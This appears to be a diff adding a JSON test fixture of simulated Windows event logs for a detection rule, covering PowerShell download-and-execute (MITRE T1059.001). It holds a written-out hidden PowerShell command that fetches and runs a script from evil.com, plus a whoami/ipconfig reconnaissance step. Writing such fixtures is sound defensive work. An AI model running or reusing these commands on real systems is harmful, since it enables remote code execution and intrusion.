@@ -1,0 +1,54 @@
+{
+  "scenario": {
+    "id": "powershell_download_execution",
+    "name": "PowerShell Download and Execute",
+    "description": "PowerShell used to download and execute malicious payload - common initial access technique",
+    "is_malicious": true,
+    "mitre_technique": "T1059.001",
+    "mitre_tactic": "Execution",
+    "expected_rule_ids": [],
+    "tags": ["powershell", "download", "execution", "windows", "initial_access"]
+  },
+  "events": [
+    {
+      "timestamp": "2024-01-24T14:00:00Z",
+      "EventID": 4688,
+      "EventType": "ProcessCreate",
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "CommandLine": "powershell.exe -ExecutionPolicy Bypass -NoProfile -WindowStyle Hidden -Command \"IEX(New-Object Net.WebClient).DownloadString('http://evil.com/payload.ps1')\"",
+      "User": "DOMAIN\\user",
+      "ParentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+      "ProcessId": 6666,
+      "ParentProcessId": 7777
+    },
+    {
+      "timestamp": "2024-01-24T14:00:01Z",
+      "EventID": 4104,
+      "EventType": "ScriptBlockLogging",
+      "ScriptBlockText": "IEX(New-Object Net.WebClient).DownloadString('http://evil.com/payload.ps1')",
+      "Path": "",
+      "ScriptBlockId": "abc123"
+    },
+    {
+      "timestamp": "2024-01-24T14:00:02Z",
+      "EventID": 3,
+      "EventType": "NetworkConnection",
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "DestinationIp": "203.0.113.100",
+      "DestinationPort": 80,
+      "DestinationHostname": "evil.com",
+      "Protocol": "tcp"
+    },
+    {
+      "timestamp": "2024-01-24T14:00:05Z",
+      "EventID": 4688,
+      "EventType": "ProcessCreate",
+      "Image": "C:\\Windows\\System32\\cmd.exe",
+      "CommandLine": "cmd.exe /c whoami && ipconfig /all",
+      "User": "DOMAIN\\user",
+      "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "ProcessId": 8888,
+      "ParentProcessId": 6666
+    }
+  ]
+}
